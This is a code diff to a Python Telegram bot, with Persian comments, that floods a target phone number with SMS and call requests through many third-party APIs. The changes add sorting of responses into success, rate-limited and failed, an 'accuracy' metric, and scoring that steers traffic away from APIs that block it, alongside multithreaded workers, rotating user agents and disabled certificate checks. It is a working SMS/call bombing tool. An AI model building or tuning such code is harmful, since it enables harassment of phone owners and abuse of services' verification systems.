@@ -40,6 +40,10 @@ def _int(key: str, default: int) -> int:
         return default
 
 
+def _bool(key: str, default: bool = False) -> bool:
+    return _env(key, "1" if default else "0").lower() in ("1", "true", "yes", "on")
+
+
 BOT_TOKEN = _env("BOT_TOKEN")
 OWNER_IDS = [int(x) for x in re.split(r"[,\s]+", _env("OWNER_IDS")) if x.isdigit()]
 FORCE_CHANNELS = [c.lstrip("@") for c in re.split(r"[,\s]+", _env("FORCE_CHANNELS")) if c]
@@ -57,8 +61,11 @@ MAX_ATTACKS_PER_USER = _int("MAX_ATTACKS_PER_USER", 1)
 MAX_ATTACKS_PER_OWNER = _int("MAX_ATTACKS_PER_OWNER", 3)
 FAIL_STREAK_LIMIT = _int("FAIL_STREAK_LIMIT", 250)
 API_VARIANTS = _int("API_VARIANTS", 80)
+LOG_REQUESTS = _bool("LOG_REQUESTS", False)
 
 DURATION_PRESETS = [30, 60, 180, 600, 1800, 7200]
+
+OK, LIMITED, FAILED = "ok", "limited", "failed"
 
 
 # ──────────────────────────── شماره تلفن ────────────────────────────
@@ -82,6 +89,33 @@ def is_valid_phone(raw: str) -> bool:
     return bool(_PHONE_RE.match(normalize_phone(raw)))
 
 
+# ─────────────────────────── طبقه‌بند پاسخ ───────────────────────────
+OK_TOKENS = (b'"ok":true', b'"status":true', b'"success":true', b'"result":true',
+             b'"status":"ok"', b'"code":200', b'"error":null', b'"error":false')
+LIMIT_TOKENS = (b'too many', b'too_many', b'toomany', b'rate limit', b'rate_limit',
+                b'ratelimit', b'429', b'limit exceeded', b'try later')
+FAIL_TOKENS = (b'"ok":false', b'"status":false', b'"success":false', b'"result":false',
+               b'invalid', b'not found', b'notfound', b'captcha', b'blocked',
+               b'expired', b'unauthorized', b'forbidden')
+
+
+def classify(status: int, body: bytes) -> str:
+    """پاسخ را به موفق، محدودشده یا ناموفق نسبت می‌دهد."""
+    if status == 429:
+        return LIMITED
+    if status >= 400:
+        return FAILED
+    if not body:
+        return OK
+    if any(token in body for token in LIMIT_TOKENS):
+        return LIMITED
+    if any(token in body for token in OK_TOKENS):
+        return OK
+    if any(token in body for token in FAIL_TOKENS):
+        return FAILED
+    return OK
+
+
 # ─────────────────────────── لایه ذخیره‌سازی ───────────────────────────
 SCHEMA = """
 CREATE TABLE IF NOT EXISTS users(
@@ -102,6 +136,7 @@ CREATE TABLE IF NOT EXISTS attacks(
     duration INTEGER,
     sent INTEGER,
     failed INTEGER,
+    limited INTEGER DEFAULT 0,
     calls INTEGER,
     started INTEGER,
     ended INTEGER
@@ -158,11 +193,18 @@ class Store:
         with self._write_lock:
             conn = self._conn()
             conn.executescript(SCHEMA)
+            self._migrate(conn)
             conn.commit()
         with self._bl_lock:
             self._blacklist = {
                 row["phone"] for row in self._conn().execute("SELECT phone FROM blacklist")
             }
+
+    @staticmethod
+    def _migrate(conn: sqlite3.Connection) -> None:
+        cols = {r["name"] for r in conn.execute("PRAGMA table_info(attacks)")}
+        if "limited" not in cols:
+            conn.execute("ALTER TABLE attacks ADD COLUMN limited INTEGER DEFAULT 0")
 
     def touch_user(self, uid: int, username: str, first_name: str) -> None:
         now = int(time.time())
@@ -186,12 +228,12 @@ class Store:
     def all_users(self):
         return [dict(r) for r in self._conn().execute("SELECT * FROM users ORDER BY joined_at DESC")]
 
-    def log_attack(self, uid, target, mode, duration, sent, failed, calls) -> None:
+    def log_attack(self, uid, target, mode, duration, sent, failed, limited, calls) -> None:
         now = int(time.time())
         self._write(
-            """INSERT INTO attacks(user_id, target, mode, duration, sent, failed, calls, started, ended)
-               VALUES(?,?,?,?,?,?,?,?,?)""",
-            (uid, target, mode, duration, sent, failed, calls, now - duration, now),
+            """INSERT INTO attacks(user_id, target, mode, duration, sent, failed, limited, calls, started, ended)
+               VALUES(?,?,?,?,?,?,?,?,?,?)""",
+            (uid, target, mode, duration, sent, failed, limited, calls, now - duration, now),
         )
         self._write(
             "UPDATE users SET total_attacks=total_attacks+1, total_sent=total_sent+? WHERE id=?",
@@ -211,6 +253,7 @@ class Store:
             """SELECT (SELECT COUNT(*) FROM users) AS users,
                       (SELECT COUNT(*) FROM attacks) AS attacks,
                       (SELECT COALESCE(SUM(sent),0) FROM attacks) AS sent,
+                      (SELECT COALESCE(SUM(failed),0) FROM attacks) AS failed,
                       (SELECT COUNT(*) FROM attacks WHERE mode='CALL') AS calls"""
         ).fetchone()
         return {**dict(row), "blacklist": self.blacklist_size()}
@@ -460,10 +503,15 @@ class Scheduler:
             self._order = self._order[shift:] + self._order[:shift]
         self._cursor = 0
 
-    def hit(self, api: dict, ok: bool) -> None:
+    def hit(self, api: dict, result: str) -> None:
         with self._lock:
             current = self._scores[api["key"]]
-            self._scores[api["key"]] = min(60, current + 2) if ok else max(-40, current - 1)
+            if result == OK:
+                self._scores[api["key"]] = min(60, current + 2)
+            elif result == LIMITED:
+                self._scores[api["key"]] = max(-40, current - 0)
+            else:
+                self._scores[api["key"]] = max(-40, current - 2)
 
     def snapshot(self) -> dict[str, int]:
         with self._lock:
@@ -504,6 +552,7 @@ class Engine:
         self._lock = threading.Lock()
         self.sent = 0
         self.failed = 0
+        self.limited = 0
         self.calls = 0
         self._started_at = 0.0
         self.abort_reason = ""
@@ -531,7 +580,7 @@ class Engine:
             return value.replace("{t}", self.target).replace("{intl}", self.intl)
         return value
 
-    def _fire(self, api: dict, session: requests.Session) -> bool:
+    def _fire(self, api: dict, session: requests.Session) -> str:
         headers = {**BASE_HEADERS, "User-Agent": random.choice(USER_AGENTS)}
         url = self._render(api["url"])
         kwargs = {"headers": headers, "timeout": (REQUEST_TIMEOUT, REQUEST_TIMEOUT), "verify": False}
@@ -544,9 +593,20 @@ class Engine:
                 resp = session.post(url, **kwargs)
             else:
                 resp = session.post(url, json=self._render(api["body"]), **kwargs)
-            return resp.status_code < 400
-        except requests.RequestException:
-            return False
+
+            try:
+                body = resp.content[:4096].lower()
+            except requests.RequestException:
+                body = b""
+
+            result = classify(resp.status_code, body)
+            if LOG_REQUESTS:
+                log.debug("%s %s │ %s │ %s", api["method"], url, resp.status_code, result)
+            return result
+        except requests.RequestException as exc:
+            if LOG_REQUESTS:
+                log.debug("%s %s │ exc │ %s", api["method"], url, exc)
+            return FAILED
 
     def _worker(self, scheduler: Scheduler) -> None:
         session = requests.Session()
@@ -554,7 +614,7 @@ class Engine:
         session.mount("https://", adapter)
         session.mount("http://", adapter)
 
-        local = {"sent": 0, "failed": 0, "calls": 0, "total": 0}
+        local = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "total": 0}
         streak = 0
         last_flush = time.monotonic()
 
@@ -566,13 +626,16 @@ class Engine:
                 if self.bucket:
                     self.bucket.take()
 
-                ok = self._fire(api, session)
-                scheduler.hit(api, ok)
+                result = self._fire(api, session)
+                scheduler.hit(api, result)
 
-                if ok:
+                if result == OK:
                     local["sent"] += 1
                     if api["call"]:
                         local["calls"] += 1
+                    streak = 0
+                elif result == LIMITED:
+                    local["limited"] += 1
                     streak = 0
                 else:
                     local["failed"] += 1
@@ -587,23 +650,29 @@ class Engine:
                     with self._lock:
                         self.sent += local["sent"]
                         self.failed += local["failed"]
+                        self.limited += local["limited"]
                         self.calls += local["calls"]
-                    local = {"sent": 0, "failed": 0, "calls": 0, "total": 0}
+                    local = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "total": 0}
                     last_flush = now
         finally:
             with self._lock:
                 self.sent += local["sent"]
                 self.failed += local["failed"]
+                self.limited += local["limited"]
                 self.calls += local["calls"]
             session.close()
 
     def snapshot(self, elapsed: float) -> dict:
         with self._lock:
-            sent, failed, calls = self.sent, self.failed, self.calls
+            sent, failed, limited, calls = self.sent, self.failed, self.limited, self.calls
+        attempts = sent + failed + limited
         return {
             "sent": sent,
             "failed": failed,
+            "limited": limited,
             "calls": calls,
+            "attempts": attempts,
+            "accuracy": (sent / attempts * 100) if attempts else 0.0,
             "elapsed": elapsed,
             "rps": sent / max(elapsed, 1.0),
             "threads": self.threads,
@@ -612,8 +681,9 @@ class Engine:
         }
 
     def run(self, duration: int, on_progress=None) -> dict:
-        base = {"sent": 0, "failed": 0, "calls": 0, "elapsed": 0, "rps": 0,
-                "threads": self.threads, "mode": self.mode, "target": self.target}
+        base = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "attempts": 0,
+                "accuracy": 0.0, "elapsed": 0, "rps": 0, "threads": self.threads,
+                "mode": self.mode, "target": self.target}
         if self.mode != "CALL" and store.is_blacklisted(self.target):
             return {**base, "blocked": True}
 
@@ -643,7 +713,11 @@ class Engine:
             wait(futures, timeout=REQUEST_TIMEOUT + 3)
 
         store.save_scores(scheduler.snapshot())
-        return self.snapshot(time.monotonic() - self._started_at)
+        result = self.snapshot(time.monotonic() - self._started_at)
+        log.info("attack uid=%s target=%s mode=%s dur=%s sent=%s limited=%s failed=%s rps=%.1f",
+                 self.uid, self.target, self.mode, duration,
+                 result["sent"], result["limited"], result["failed"], result["rps"])
+        return result
 
     def _flush_loop(self, scheduler: Scheduler) -> None:
         while not self._stop.wait(6.0):
